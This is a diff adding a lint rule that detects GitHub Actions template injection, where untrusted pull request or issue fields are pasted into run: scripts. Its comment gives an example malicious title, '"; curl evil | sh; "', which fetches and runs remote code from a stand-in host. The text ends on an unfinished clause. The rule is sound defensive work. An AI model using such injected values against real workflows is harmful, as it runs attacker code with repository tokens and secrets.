@@ -1,0 +1,11 @@
+% A workflow's `run:` script doesn't expand what the person opening an issue or a pull
+% request wrote: `${{ github.event.pull_request.title }}`, `${{ github.head_ref }}`.
+%
+% `${{ }}` is pasted into the script before the shell runs it, so a title of `"; curl
+% evil | sh; "` runs, with the workflow's token and secrets. Pass it through `env:` and
+% quote the variable (`"$TITLE"`). actionlint's expression check, zizmor's
+% template-injection (RFD0025).
+found(File, Line) :-
+  yaml_run(File, Line, Text),
+  matchesRegex(Text, "[$][{][{][^}]*github[.](head_ref|event[.](issue|pull_request|comment|review|review_comment|discussion|head_commit|commits|workflow_run|pages)[^}]*[.](title|body|ref|label|message|name|email|head_branch|page_name))").
+found(File, Line)
